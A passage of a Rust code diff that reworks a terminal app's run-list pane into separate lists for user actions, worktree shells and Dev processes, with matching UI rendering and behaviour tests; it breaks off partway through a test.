+    let running_name = last.filter(|last| last.live).and(last_name.clone());
+    let untrusted = actions.iter().any(|action| action.needs_trust);
+    let subtitle = vec![if untrusted {
         MenuPaneLine {
             text: "\"needs trust\": from deckhand.json, reviewed first".to_owned(),
             color: Some(THEME.warn),
         }
     } else {
         MenuPaneLine {
-            text: "Dev, then your actions (global defaults and repository)".to_owned(),
+            text: "Your actions, one at a time per worktree (global defaults and repository)".to_owned(),
             color: None,
         }
     }];
-    let mut items = Vec::new();
-    if let Some(dev) = props.dev {
-        items.push(MenuItem {
-            key: "__dev".to_owned(),
-            label: "Dev".to_owned(),
-            description: Some(dev_command.clone()),
-            status: Some(if dev.running {
-                RowStatus {
-                    text: "● running".to_owned(),
-                    color: Some(THEME.success),
-                }
+    let items = actions
+        .iter()
+        .map(|action| MenuItem {
+            key: action.name.clone(),
+            label: action.name.clone(),
+            description: Some(action.command.clone()),
+            status: if last_name.as_deref() == Some(action.name.as_str()) {
+                last.map(action_state)
             } else {
-                RowStatus {
-                    text: "○ stopped".to_owned(),
-                    color: Some(THEME.muted),
-                }
-            }),
+                action.needs_trust.then(|| RowStatus {
+                    text: "· needs trust".to_owned(),
+                    color: Some(THEME.warn),
+                })
+            },
             ..MenuItem::default()
-        });
+        })
+        .collect();
+    let mut output = OutputView::default();
+    let details = selected.map(|selected| {
+        let mut lines = vec![cut(format!("$ {}", selected.command), Some(THEME.active))];
+        if selected.needs_trust {
+            let fallback = match selected.fallback.as_ref() {
+                Some(fallback) if !fallback.is_empty() => {
+                    format!(" (s runs the global {} instead: {fallback})", selected.name)
+                }
+                _ => String::new(),
+            };
+            lines.push(colored(
+                format!(
+                    "From this repo's deckhand.json, not trusted yet: Enter shows it for review before anything runs{fallback}."
+                ),
+                THEME.warn,
+            ));
+        }
+        let shows_last = last_name.as_deref() == Some(selected.name.as_str());
+        match (&running_name, last) {
+            (Some(name), _) if *name != selected.name => lines.push(colored(
+                format!("{name} is still running in this worktree: x twice on its row stops it, then run another."),
+                THEME.warn,
+            )),
+            (_, Some(record)) if shows_last => {
+                // Its output, newest at the bottom; J/K scroll it up and back.
+                let text = if record.content.is_empty() {
+                    if record.live { "Running…" } else { "(no output)" }
+                } else {
+                    record.content.as_str()
+                };
+                let all: Vec<&str> = text.trim_end_matches('\n').split('\n').collect();
+                let rows = output_rows.unwrap_or(all.len()).max(1);
+                let max = all.len().saturating_sub(rows);
+                let scroll = props.output_scroll.min(max);
+                let end = all.len() - scroll;
+                let start = end.saturating_sub(rows);
+                output = OutputView { page: rows, max };
+                if output_rows.is_some() {
+                    lines.extend(all[start..end].iter().map(|line| cut((*line).to_owned(), None)));
+                }
+            }
+            _ => lines.push(DetailLine {
+                text: "Enter runs it in this worktree, in its own process (your shells and Dev keep running); its output shows here.".to_owned(),
+                ..DetailLine::default()
+            }),
+        }
+        let title = match last.filter(|_| shows_last) {
+            Some(record) if output.max > 0 => format!(
+                "{} · {}{}",
+                selected.name,
+                action_state(record).text,
+                if props.output_scroll > 0 { " · ↑ scrolled, J for newer" } else { " · K for older" }
+            ),
+            Some(record) => format!("{} · {}", selected.name, action_state(record).text),
+            None => selected.name.clone(),
+        };
+        MenuPaneDetails { title, lines }
+    });
+    let on_running = selected.is_some_and(|selected| running_name.as_deref() == Some(selected.name.as_str()));
+    let mut hint = vec![HintPart::from(if on_running {
+        "enter full screen"
+    } else if selected.is_some_and(|selected| last_name.as_deref() == Some(selected.name.as_str())) {
+        "enter run again"
+    } else {
+        "enter run"
+    })];
+    if on_running {
+        hint.push(HintPart::from("x stop"));
     }
-    items.extend(processes.iter().map(|process| MenuItem {
-        key: format!("__dev:{}", process.name),
-        label: format!("  {}", process.name),
-        description: Some(process.command.clone()),
-        status: Some(if process.running {
-            RowStatus {
-                text: "● running".to_owned(),
-                color: Some(THEME.success),
-            }
-        } else {
-            RowStatus {
-                text: "○ stopped".to_owned(),
-                color: Some(THEME.muted),
-            }
-        }),
-        ..MenuItem::default()
-    }));
-    items.extend(actions.iter().map(|action| MenuItem {
-        key: action.name.clone(),
-        label: action.name.clone(),
-        description: Some(action.command.clone()),
-        status: if running_name.as_deref() == Some(action.name.as_str()) {
-            Some(RowStatus {
-                text: "● running".to_owned(),
-                color: Some(THEME.success),
-            })
-        } else {
-            action.needs_trust.then(|| RowStatus {
-                text: "· needs trust".to_owned(),
-                color: Some(THEME.warn),
-            })
-        },
-        ..MenuItem::default()
-    }));
-    items.extend(shells.iter().map(|shell| {
-        MenuItem {
+    if output.max > 0 {
+        hint.push(HintPart::from("J/K scroll"));
+    }
+    hint.push(HintPart::from("esc close"));
+    RunList {
+        title: "Run",
+        subtitle,
+        items,
+        details,
+        hint,
+        empty: "No actions configured (C → Settings › Actions adds one)",
+        output,
+    }
+}
+
+fn shells_list(props: &ActionPickerPaneProps<'_>) -> RunList {
+    // The worktree has at least its first shell.
+    let first = [ShellRow {
+        id: 0,
+        label: "Shell".to_owned(),
+    }];
+    let shells = if props.shells.is_empty() {
+        &first[..]
+    } else {
+        props.shells
+    };
+    let can_open = shells.len() < MAX_SHELLS;
+    let on_shell = shells.get(props.selected_index);
+    let on_new = can_open && props.selected_index == shells.len();
+    let mut items: Vec<MenuItem> = shells
+        .iter()
+        .map(|shell| MenuItem {
             key: format!("__shell:{}", shell.id),
             label: shell.label.clone(),
-            description: Some(
-                if shells.len() < 2 {
-                    "the worktree's shell · x restarts it"
-                } else if shell.id == 0 {
-                    "x restarts it"
-                } else {
-                    "x closes it"
-                }
-                .to_owned(),
-            ),
+            description: Some(if shell.id == 0 { "x restarts it" } else { "x closes it" }.to_owned()),
             ..MenuItem::default()
-        }
-    }));
+        })
+        .collect();
     if can_open {
         items.push(MenuItem {
             key: "__new_shell".to_owned(),
@@ -792,54 +992,26 @@ fn run_list(props: &ActionPickerPaneProps<'_>) -> RunList {
             ..MenuItem::default()
         });
     }
-
-    let details = if let Some(process) = on_process {
-        let mut lines = vec![
-            command_line(process.command.clone()),
-            DetailLine {
-                text: if process.running {
-                    "Running: Enter shows it, x twice stops it; the other Dev processes keep running.".to_owned()
-                } else {
-                    "Enter starts it alone; Enter on Dev (or D) starts every process.".to_owned()
-                },
-                ..DetailLine::default()
-            },
-        ];
-        if let Some(name) = &running_name {
-            lines.push(colored(
-                format!("{name} is still running in this worktree: x twice on its row stops it."),
-                THEME.warn,
-            ));
-        }
-        Some(MenuPaneDetails {
-            title: format!("Dev · {}", process.name),
-            lines,
-        })
-    } else if let Some(shell) = on_shell {
-        let mut lines = vec![DetailLine {
-            text: if shell.id == 0 {
-                "Enter shows it. x twice stops the shell and everything running in it, then starts a fresh one. Anything that ignores the hangup is killed 2 s later."
-            } else {
-                "Enter shows it. x twice closes it, stopping everything running in it."
-            }
-            .to_owned(),
-            ..DetailLine::default()
-        }];
-        lines.push(colored(
-            "Every session in this worktree shares its shells; Dev and actions keep running.".to_owned(),
-            THEME.muted,
-        ));
-        if let Some(name) = &running_name {
-            lines.push(colored(
-                format!("{name} is still running in this worktree: x twice on its row stops it."),
-                THEME.warn,
-            ));
-        }
+    let details = if let Some(shell) = on_shell {
         Some(MenuPaneDetails {
             title: shell.label.clone(),
-            lines,
+            lines: vec![
+                DetailLine {
+                    text: if shell.id == 0 {
+                        "Enter shows it. x twice stops the shell and everything running in it, then starts a fresh one. Anything that ignores the hangup is killed 2 s later."
+                    } else {
+                        "Enter shows it. x twice closes it, stopping everything running in it."
+                    }
+                    .to_owned(),
+                    ..DetailLine::default()
+                },
+                colored(
+                    "Every session in this worktree shares its shells; Dev and actions keep running.".to_owned(),
+                    THEME.muted,
+                ),
+            ],
         })
-    } else if on_new_shell {
+    } else if on_new {
         Some(MenuPaneDetails {
             title: "New shell".to_owned(),
             lines: vec![
@@ -855,115 +1027,119 @@ fn run_list(props: &ActionPickerPaneProps<'_>) -> RunList {
                 ),
             ],
         })
-    } else if on_dev {
-        let running = props.dev.is_some_and(|dev| dev.running);
-        let mut lines = vec![
-            command_line(dev_command.clone()),
-            DetailLine {
-                text: if running {
-                    "Running in this worktree: Enter shows it, x twice stops it.".to_owned()
-                } else {
-                    "Enter starts it in this worktree; its output is on the Dev tab, shared by every session there."
-                        .to_owned()
-                },
-                ..DetailLine::default()
-            },
-        ];
-        if let Some(name) = &running_name {
-            lines.push(colored(
-                format!("{name} is still running in this worktree: x twice on its row stops it."),
-                THEME.warn,
-            ));
-        }
-        Some(MenuPaneDetails {
-            title: "Dev".to_owned(),
-            lines,
-        })
     } else {
-        selected.map(|selected| {
-            let mut lines = vec![command_line(selected.command.clone())];
-            if selected.needs_trust {
-                let fallback = match selected.fallback.as_ref() {
-                    Some(fallback) if !fallback.is_empty() => {
-                        format!(" (s runs the global {} instead: {fallback})", selected.name)
-                    }
-                    _ => String::new(),
-                };
-                lines.push(colored(
-                    format!(
-                        "From this repo's deckhand.json, not trusted yet: Enter shows it for review before anything runs{fallback}."
-                    ),
-                    THEME.warn,
-                ));
-            }
-            lines.push(match &running_name {
-                Some(name) if *name == selected.name => DetailLine {
-                    text: "Running on the Terminal tab: Enter shows it, x twice stops it.".to_owned(),
-                    ..DetailLine::default()
-                },
-                Some(name) => colored(
-                    format!("{name} is still running in this worktree: x twice on its row stops it, then run another."),
-                    THEME.warn,
-                ),
-                None => DetailLine {
-                    text: "Runs on the Terminal tab beside your shell (v switches), one action at a time per worktree; Dev keeps running.".to_owned(),
-                    ..DetailLine::default()
-                },
-            });
-            MenuPaneDetails {
-                title: "Selected command".to_owned(),
-                lines,
-            }
-        })
+        None
     };
-
-    // Enter starts what is stopped and opens what runs; x (twice) stops the selected row only.
-    let dev_running = props.dev.is_some_and(|dev| dev.running);
-    let action_running = selected.is_some_and(|selected| running_name.as_deref() == Some(selected.name.as_str()));
-    let (enter, x) = if let Some(process) = on_process {
-        if process.running {
-            (
-                format!("enter show {}", process.name),
-                Some(format!("x stop {}", process.name)),
-            )
-        } else {
-            (format!("enter start {}", process.name), None)
-        }
-    } else if let Some(shell) = on_shell {
+    let mut hint = Vec::new();
+    if let Some(shell) = on_shell {
         let name = shell_noun(&shell.label);
-        (
-            format!("enter show {name}"),
-            Some(if shell.id == 0 {
+        hint.push(HintPart::from(format!("enter show {name}").as_str()));
+        hint.push(HintPart::from(
+            if shell.id == 0 {
                 format!("x restart {name}")
             } else {
                 format!("x close {name}")
-            }),
-        )
-    } else if on_new_shell {
-        ("enter open a shell".to_owned(), None)
-    } else if on_dev {
-        if dev_running {
-            ("enter show Dev".to_owned(), Some("x stop Dev".to_owned()))
-        } else {
-            ("enter start Dev".to_owned(), None)
-        }
-    } else if action_running {
-        let name = running_name.clone().unwrap_or_default();
-        (format!("enter show {name}"), Some(format!("x stop {name}")))
-    } else {
-        ("enter run".to_owned(), None)
-    };
-    let mut hint: Vec<HintPart> = vec![HintPart::from(enter.as_str())];
-    if let Some(x) = x {
-        hint.push(HintPart::from(x.as_str()));
+            }
+            .as_str(),
+        ));
+    } else if on_new {
+        hint.push(HintPart::from("enter open a shell"));
     }
-    hint.push(HintPart::from("esc cancel"));
-
+    hint.push(HintPart::from("esc close"));
     RunList {
-        subtitle,
+        title: "Shells",
+        subtitle: vec![MenuPaneLine {
+            text: "This worktree's shells, shared by its sessions".to_owned(),
+            color: None,
+        }],
         items,
         details,
         hint,
+        empty: "No shells",
+        output: OutputView::default(),
+    }
+}
+
+fn processes_list(props: &ActionPickerPaneProps<'_>) -> RunList {
+    let processes = props.processes;
+    let untrusted = props.project.is_some_and(|project| {
+        project.needs_review
+            && project
+                .project
+                .config
+                .dev_command
+                .as_ref()
+                .is_some_and(|dev| dev.text() != Some(""))
+    });
+    let state = |running: bool| {
+        if running {
+            RowStatus {
+                text: "● running".to_owned(),
+                color: Some(THEME.success),
+            }
+        } else {
+            RowStatus {
+                text: "○ stopped".to_owned(),
+                color: Some(THEME.muted),
+            }
+        }
+    };
+    let items = processes
+        .iter()
+        .map(|process| MenuItem {
+            key: format!("__dev:{}", process.name),
+            label: process.name.clone(),
+            description: Some(process.command.clone()),
+            status: Some(state(process.running)),
+            ..MenuItem::default()
+        })
+        .collect();
+    let on = processes.get(props.selected_index);
+    let details = on.map(|process| MenuPaneDetails {
+        title: process.name.clone(),
+        lines: vec![
+            cut(process.command.clone(), Some(THEME.active)),
+            DetailLine {
+                text: if process.running {
+                    "Running: Enter shows it on the Dev tab, x twice stops it; the other processes keep running."
+                } else {
+                    "Enter starts it alone (D starts every process). Starting Dev here stops it in the repository's other worktrees."
+                }
+                .to_owned(),
+                ..DetailLine::default()
+            },
+        ],
+    });
+    let hint = match on {
+        Some(process) if process.running => vec![
+            HintPart::from(format!("enter show {}", process.name).as_str()),
+            HintPart::from(format!("x stop {}", process.name).as_str()),
+            HintPart::from("esc close"),
+        ],
+        Some(process) => vec![
+            HintPart::from(format!("enter start {}", process.name).as_str()),
+            HintPart::from("esc close"),
+        ],
+        None => vec![HintPart::from("esc close")],
+    };
+    RunList {
+        title: "Dev processes",
+        subtitle: vec![if untrusted {
+            MenuPaneLine {
+                text: "From deckhand.json, not trusted yet: starting one reviews it first".to_owned(),
+                color: Some(THEME.warn),
+            }
+        } else {
+            MenuPaneLine {
+                text: "Start or stop one alone; D starts and stops them all".to_owned(),
+                color: None,
+            }
+        }],
+        items,
+        details,
+        hint,
+        empty: "Dev runs one command: D starts or stops it",
+        output: OutputView::default(),
     }
 }
 
@@ -977,7 +1153,7 @@ mod tests {
     use crate::app::state::AppProps;
     use crate::app::test_support::{app, session};
     use deckhand_core::key::Key;
-    use deckhand_protocol::data::SessionStatus;
+    use deckhand_protocol::data::{SessionStatus, UiExitResult};
     use tokio::sync::mpsc::UnboundedReceiver;
 
     fn project(config: Value, effective: Value, trusted: bool, needs_review: bool) -> ProjectInfo {
@@ -1038,6 +1214,19 @@ mod tests {
             .join(" ")
     }
 
+    /// The actions list of `project`, `selected_index` 0, nothing run yet.
+    fn actions<'a>(project: &'a ProjectInfo) -> ActionPickerPaneProps<'a> {
+        ActionPickerPaneProps {
+            kind: RunListKind::Actions,
+            project: Some(project),
+            last: None,
+            processes: &[],
+            shells: &[],
+            selected_index: 0,
+            output_scroll: 0,
+        }
+    }
+
     fn picker_app() -> (App, UnboundedReceiver<Update<App>>) {
         let (mut app, rx) = app(AppProps::default());
         app.data.repo_sessions = vec![session("a", "Alpha", SessionStatus::Running)];
@@ -1045,14 +1234,19 @@ mod tests {
         (app, rx)
     }
 
-    fn open_with(app: &mut App, project: ProjectInfo, session_id: Option<&str>) {
+    fn open_kind(app: &mut App, project: ProjectInfo, session_id: Option<&str>, kind: RunListKind) {
         app.action_picker.action_project = Some(ActionProject {
             project,
             cwd: "/repo".to_owned(),
             session_id: session_id.map(str::to_owned),
         });
+        app.action_picker.kind = kind;
         app.action_picker.action_index = 0;
         app.set_mode(Mode::PickAction);
+    }
+
+    fn open_with(app: &mut App, project: ProjectInfo, session_id: Option<&str>) {
+        open_kind(app, project, session_id, RunListKind::Actions);
     }
 
     fn pressed(set: impl FnOnce(&mut Key)) -> Input {
@@ -1075,110 +1269,112 @@ mod tests {
     #[test]
     fn the_run_list_renders_like_the_snapshot() {
         let project = untrusted();
-        let props = ActionPickerPaneProps {
-            project: Some(&project),
-            running: None,
-            dev: Some(DevRow { running: false }),
-            processes: &[],
-            shells: &[],
-            selected_index: 0,
-        };
         // The right pane of the 130x36 app: 98 columns, 31 rows.
-        let got = render(&props, 98, 31);
+        let got = render(&actions(&project), 98, 31);
         deckhand_testkit::assert_snapshot("fixtures/ui/panes/43-run-list.txt", &got.join("\n"));
     }
 
     #[test]
-    fn the_pane_lists_dev_then_the_actions_with_the_selected_ones_details() {
+    fn a_failed_actions_output_fills_the_list_and_shows_its_end() {
         let project = trusted();
+        let content: String = (1..=80).map(|line| format!("FAIL test {line}\n")).collect();
+        let record: ActionRecord = serde_json::from_value(json!({
+            "content": content, "live": false, "name": "build", "command": "make build", "sessionId": "a",
+            "workspace": "/repo", "exitCode": 1
+        }))
+        .unwrap_or_default();
         let props = ActionPickerPaneProps {
-            project: Some(&project),
-            running: None,
-            dev: Some(DevRow { running: true }),
-            processes: &[],
-            shells: &[],
-            selected_index: 0,
+            last: Some(&record),
+            ..actions(&project)
         };
-        let text = shown(&render(&props, 100, 24));
-        assert!(text.contains("Dev, then your actions (global defaults and repository)"));
-        assert!(text.contains("Dev          make dev") && text.contains("● running"));
-        assert!(text.contains("build        make build"));
-        assert!(text.contains("Running in this worktree: Enter shows it, x twice stops it."));
-        assert!(text.contains("enter show Dev • x stop Dev • esc cancel"));
-        let on_build = ActionPickerPaneProps {
+        let got = render(&props, 98, 31);
+        deckhand_testkit::assert_snapshot("fixtures/ui/panes/44-run-list-output.txt", &got.join("\n"));
+    }
+
+    #[test]
+    fn the_actions_list_says_what_enter_does() {
+        let project = trusted();
+        let text = shown(&render(&actions(&project), 100, 24));
+        assert!(text.contains("Your actions, one at a time per worktree"), "{text}");
+        assert!(text.contains("❯ build") && text.contains("lint"), "{text}");
+        assert!(!text.contains("make dev") && !text.contains("Shell"), "{text}");
+        assert!(
+            text.contains("Enter runs it in this worktree, in its own process"),
+            "{text}"
+        );
+        assert!(text.contains("enter run • esc close"), "{text}");
+    }
+
+    #[test]
+    fn the_last_actions_output_shows_under_its_row_newest_last_and_scrolls() {
+        let project = trusted();
+        let content: String = (1..=100).map(|line| format!("line {line}\n")).collect();
+        let record: ActionRecord = serde_json::from_value(json!({
+            "content": content, "live": false, "name": "build", "command": "make build", "sessionId": "a",
+            "workspace": "/repo", "exitCode": 0
+        }))
+        .unwrap_or_default();
+        let props = ActionPickerPaneProps {
+            last: Some(&record),
+            ..actions(&project)
+        };
+        let area = Rect::new(0, 0, 100, 30);
+        let mut buf = Buffer::empty(area);
+        let view = render_action_picker_pane(&props, &mut buf, area);
+        let text = shown(&rows_of(&buf));
+        assert!(text.contains("build · ✓ exit 0 · K for older"), "{text}");
+        assert!(text.contains("line 100") && !text.contains("line 1 "), "{text}");
+        assert!(text.contains("enter run again • J/K scroll • esc close"), "{text}");
+        assert!(view.page > 0 && view.max == 100 - view.page, "{view:?}");
+        // Scrolled up a page: older lines, not the newest.
+        let scrolled = ActionPickerPaneProps {
+            output_scroll: view.page,
+            ..props
+        };
+        let text = shown(&render(&scrolled, 100, 30));
+        assert!(
+            !text.contains("line 100") && text.contains("↑ scrolled, J for newer"),
+            "{text}"
+        );
+        // Another action's row: its command, and what Enter does.
+        let lint = ActionPickerPaneProps {
             selected_index: 1,
             ..props
         };
-        let text = shown(&render(&on_build, 100, 24));
-        assert!(text.contains("Selected command"));
-        assert!(text.contains("Runs on the Terminal tab beside your shell (v switches)"));
-        assert!(text.contains("enter run • esc cancel"));
-        // Without a workspace there is no Dev row and the first action is row 0.
-        let no_dev = ActionPickerPaneProps {
-            dev: None,
-            selected_index: 1,
-            ..props
-        };
-        let text = shown(&render(&no_dev, 100, 24));
-        assert!(!text.contains("Dev    make dev"));
-        assert!(text.contains("❯ lint   make lint"));
+        let text = shown(&render(&lint, 100, 30));
+        assert!(
+            !text.contains("line 100") && text.contains("enter run • esc close"),
+            "{text}"
+        );
     }
 
     #[test]
     fn a_running_action_is_named_and_only_its_row_offers_x() {
         let project = trusted();
         let record: ActionRecord = serde_json::from_value(action_record(true)).unwrap_or_default();
-        let on_dev = ActionPickerPaneProps {
-            project: Some(&project),
-            running: Some(&record),
-            dev: Some(DevRow { running: false }),
-            processes: &[],
-            shells: &[],
-            selected_index: 0,
-        };
-        let text = shown(&render(&on_dev, 100, 24));
-        assert!(text.contains("build is still running in this worktree: x twice on its row stops it."));
-        assert!(text.contains("enter start Dev • esc cancel"));
-        // Its own row says it runs; Enter shows it and x stops it.
         let on_build = ActionPickerPaneProps {
-            selected_index: 1,
-            ..on_dev
+            last: Some(&record),
+            ..actions(&project)
         };
         let text = shown(&render(&on_build, 100, 24));
+        assert!(text.contains("● running") && text.contains("Running…"), "{text}");
+        assert!(text.contains("enter full screen • x stop • esc close"), "{text}");
+        let on_lint = ActionPickerPaneProps {
+            selected_index: 1,
+            ..on_build
+        };
+        let text = shown(&render(&on_lint, 100, 24));
         assert!(
-            text.contains("build        make build") && text.contains("● running"),
+            text.contains("build is still running in this worktree: x twice on its row stops it, then run another."),
             "{text}"
         );
-        assert!(text.contains("Running on the Terminal tab: Enter shows it, x twice stops it."));
-        assert!(text.contains("enter show build • x stop build • esc cancel"));
-        let on_action = ActionPickerPaneProps {
-            selected_index: 2,
-            ..on_dev
-        };
-        let text = shown(&render(&on_action, 100, 24));
-        assert!(
-            text.contains("build is still running in this worktree: x twice on its row stops it, then run another.")
-        );
-        assert!(text.contains("enter run • esc cancel"));
-        // Dev running beside a running action: its row offers its own.
-        let both = ActionPickerPaneProps {
-            dev: Some(DevRow { running: true }),
-            ..on_dev
-        };
-        assert!(shown(&render(&both, 100, 24)).contains("enter show Dev • x stop Dev • esc cancel"));
-        // A finished action is not running.
-        let done: ActionRecord = serde_json::from_value(action_record(false)).unwrap_or_default();
-        let finished = ActionPickerPaneProps {
-            running: Some(&done),
-            ..on_dev
-        };
-        assert!(!shown(&render(&finished, 100, 24)).contains("still running"));
+        assert!(text.contains("enter run • esc close"), "{text}");
         // A nameless running action is "action".
         let mut nameless = record.clone();
         nameless.name = None;
         let unnamed = ActionPickerPaneProps {
-            running: Some(&nameless),
-            ..on_dev
+            last: Some(&nameless),
+            ..on_lint
         };
         assert!(shown(&render(&unnamed, 100, 24)).contains("action is still running"));
     }
@@ -1191,14 +1387,7 @@ mod tests {
             false,
             true,
         );
-        let props = ActionPickerPaneProps {
-            project: Some(&project),
-            running: None,
-            dev: None,
-            processes: &[],
-            shells: &[],
-            selected_index: 0,
-        };
+        let props = actions(&project);
         let text = shown(&render(&props, 110, 24));
         assert!(text.contains("\"needs trust\": from deckhand.json, reviewed first"));
         assert!(text.contains("· needs trust"));
@@ -1217,52 +1406,35 @@ mod tests {
     #[test]
     fn an_empty_list_says_how_to_add_an_action() {
         let project = project(json!({}), json!({}), true, false);
-        let props = ActionPickerPaneProps {
-            project: Some(&project),
-            running: None,
-            dev: None,
-            processes: &[],
-            shells: &[],
-            selected_index: 0,
-        };
+        let props = actions(&project);
         assert!(shown(&render(&props, 100, 12)).contains("No actions configured (C → Settings › Actions adds one)"));
         let none = ActionPickerPaneProps { project: None, ..props };
         assert!(shown(&render(&none, 100, 12)).contains("No actions configured"));
     }
 
     #[test]
-    fn the_cursor_moves_over_the_dev_row_and_the_actions() {
+    fn the_cursor_moves_over_the_actions_and_j_k_scroll_the_output() {
         let (mut app, _rx) = picker_app();
         open_with(&mut app, trusted(), Some("a"));
-        // Dev, build, lint, Shell, + New shell.
-        for (input, want) in [
-            ("j", 1),
-            ("j", 2),
-            ("j", 3),
-            ("j", 4),
-            ("j", 4),
-            ("k", 3),
-            ("g", 0),
-            ("k", 0),
-            ("G", 4),
-        ] {
+        // build, lint.
+        for (input, want) in [("j", 1), ("j", 1), ("k", 0), ("G", 1), ("g", 0)] {
             handle_pick_action(&mut app, &Input::text(input));
             assert_eq!(app.action_picker.action_index, want, "{input}");
         }
-        handle_pick_action(&mut app, &pressed(|key| key.up_arrow = true));
-        assert_eq!(app.action_picker.action_index, 3);
-        handle_pick_action(&mut app, &pressed(|key| key.down_arrow = true));
-        assert_eq!(app.action_picker.action_index, 4);
-        handle_pick_action(&mut app, &pressed(|key| key.home = true));
-        assert_eq!(app.action_picker.action_index, 0);
-        handle_pick_action(&mut app, &pressed(|key| key.end = true));
-        assert_eq!(app.action_picker.action_index, 4);
+        // K scrolls the output up a page (to its start at most), J back down.
+        app.action_picker.output_page = 10;
+        app.action_picker.output_max = 15;
+        handle_pick_action(&mut app, &Input::text("K"));
+        assert_eq!(app.action_picker.output_scroll, 10);
+        handle_pick_action(&mut app, &Input::text("K"));
+        assert_eq!(app.action_picker.output_scroll, 15);
+        handle_pick_action(&mut app, &Input::text("J"));
+        assert_eq!(app.action_picker.output_scroll, 5);
+        // Moving to another row starts at the end again.
+        handle_pick_action(&mut app, &Input::text("j"));
+        assert_eq!(app.action_picker.output_scroll, 0);
         handle_pick_action(&mut app, &pressed(|key| key.escape = true));
         assert_eq!(app.mode, Mode::Browse);
-        // A session without a workspace has no Dev or Shell row: two rows.
-        open_with(&mut app, trusted(), Some("zzz"));
-        handle_pick_action(&mut app, &Input::text("G"));
-        assert_eq!(app.action_picker.action_index, 1);
         // No rows at all stays on 0.
         open_with(&mut app, project(json!({}), json!({}), true, false), None);
         handle_pick_action(&mut app, &Input::text("j"));
@@ -1273,6 +1445,7 @@ mod tests {
     fn watch_and_run_daemon(message: &Value) -> Result<Value, String> {
         match message["type"].as_str() {
             Some("watch-action") | Some("run-action") => Ok(action_record(true)),
+            Some("watch-dev") => Ok(json!({"content": "", "live": false, "sessionId": "a"})),
             Some("stop-action") => Ok(Value::Null),
             Some("project-info") => Ok(project_info(
                 json!({"actions": {"build": "make build"}}),
@@ -1290,11 +1463,13 @@ mod tests {
             let (mut app, mut rx) = picker_app();
             let seen = connect(&mut app, watch_and_run_daemon);
             app.action_picker.action_index = 5;
+            app.action_picker.kind = RunListKind::Shells;
             open_run_list(&mut app);
             // reviewThen is busy until the project is read.
             assert!(app.messages.busy);
             settle(&mut app, &mut rx).await;
             assert_eq!(app.mode, Mode::PickAction);
+            assert_eq!(app.action_picker.kind, RunListKind::Actions);
             assert!(!app.messages.busy);
             let opened = app
                 .action_picker
@@ -1316,16 +1491,37 @@ mod tests {
             let watch = seen.iter().find(|message| message["type"] == "watch-action");
             let watch = watch.unwrap_or_else(|| panic!("no watch-action in {seen:?}"));
             assert_eq!(watch["sessionId"], "a");
-            assert_eq!(watch["cols"], i64::from(layout.preview_cols));
+            // At the width its output has under the list, so a full-width line shows whole.
+            assert_eq!(watch["cols"], i64::from(output_cols(&app)));
             assert_eq!(watch["rows"], i64::from(layout.preview_rows));
-            assert!(
-                seen.iter()
-                    .any(|message| message["type"] == "project-info" && message["cwd"] == "/repo")
-            );
             // The running states are asked for first: the list opens with them, so its rows do not change after.
             let at = |kind: &str| seen.iter().position(|message| message["type"] == kind);
             assert!(at("watch-action").is_some() && at("watch-dev").is_some());
             assert!(at("watch-action") < at("project-info") && at("watch-dev") < at("project-info"));
+        });
+    }
+
+    #[test]
+    fn r_opens_on_the_last_action_that_ran_here_so_its_output_shows() {
+        local(async {
+            let (mut app, mut rx) = picker_app();
+            let _seen = connect(&mut app, |message| match message["type"].as_str() {
+                Some("watch-action") => Ok(json!({
+                    "content": "ok", "live": false, "name": "lint", "command": "make lint", "sessionId": "a",
+                    "workspace": "/repo", "exitCode": 0
+                })),
+                Some("watch-dev") => Ok(json!({"content": "", "live": false, "sessionId": "a"})),
+                Some("project-info") => Ok(project_info(
+                    json!({}),
+                    json!({"actions": {"build": "make build", "lint": "make lint"}}),
+                    true,
+                    false,
+                )),
+                other => Err(format!("unexpected {other:?}")),
+            });
+            open_run_list(&mut app);
+            settle(&mut app, &mut rx).await;
+            assert_eq!((app.mode, app.action_picker.action_index), (Mode::PickAction, 1));
         });
     }
 
@@ -1347,8 +1543,6 @@ mod tests {
                 .unwrap_or_else(|| panic!("no project"));
             assert_eq!((opened.cwd.as_str(), opened.session_id), ("/launch", None));
             assert!(seen.borrow().iter().all(|message| message["type"] != "watch-action"));
-            // No Dev row without a session: the list has the one action.
-            assert!(!app.run_list_has_dev());
         });
     }
 
@@ -1369,20 +1563,18 @@ mod tests {
     }
 
     #[test]
-    fn enter_on_a_trusted_action_runs_it_on_the_terminal_tab() {
+    fn enter_runs_an_action_and_the_list_stays_open_for_its_output() {
         local(async {
             let (mut app, mut rx) = picker_app();
             let seen = connect(&mut app, watch_and_run_daemon);
             open_with(&mut app, trusted(), Some("a"));
-            // Row 0 is Dev, row 1 is build.
-            handle_pick_action(&mut app, &Input::text("j"));
+            let tab = app.browse.active_tab;
             handle_pick_action(&mut app, &enter());
             assert!(app.messages.busy);
             settle(&mut app, &mut rx).await;
             assert!(!app.messages.busy);
-            assert_eq!(app.mode, Mode::Browse);
-            assert_eq!(app.browse.active_tab, RightPaneTab::Terminal);
-            assert_eq!(app.panes.terminal_view, TerminalView::Action);
+            // The Terminal tab is only shells now: the run list stays, its output under it.
+            assert_eq!((app.mode, app.browse.active_tab), (Mode::PickAction, tab));
             assert!(app.panes.action.live);
             let seen = seen.borrow();
             let layout = app.layout();
@@ -1395,9 +1587,35 @@ mod tests {
                 ),
                 (Some("run-action"), Some("a"), Some("build"))
             );
-            assert_eq!(seen[0]["cols"], i64::from(layout.preview_cols));
+            assert_eq!(seen[0]["cols"], i64::from(output_cols(&app)));
             assert_eq!(seen[0]["rows"], i64::from(layout.preview_rows));
         });
+    }
+
+    #[test]
+    fn o_or_enter_on_the_running_action_opens_it_full_screen() {
+        let (mut app, _rx) = picker_app();
+        open_with(&mut app, trusted(), Some("a"));
+        // Nothing runs: o says so.
+        handle_pick_action(&mut app, &Input::text("o"));
+        assert_eq!(
+            app.messages.status_message.as_deref(),
+            Some("Nothing runs: Enter runs the selected action")
+        );
+        assert!(app.connection.exit.is_none());
+        app.panes.action = serde_json::from_value(action_record(true)).unwrap_or_default();
+        handle_pick_action(&mut app, &enter());
+        assert!(
+            matches!(
+                app.connection.exit,
+                Some(UiExitResult::Attach {
+                    target: AttachTarget::Action,
+                    ..
+                })
+            ),
+            "{:?}",
+            app.connection.exit
+        );
     }
 
     /// Trusted, with named Dev processes (`api`, `web`) and one action.
@@ -1412,7 +1630,7 @@ mod tests {
     }
 
     #[test]
-    fn dev_processes_get_rows_that_start_show_and_stop_each_one() {
+    fn t_on_the_dev_tab_lists_the_processes_to_start_show_and_stop_each_one() {
         local(async {
             let (mut app, mut rx) = picker_app();
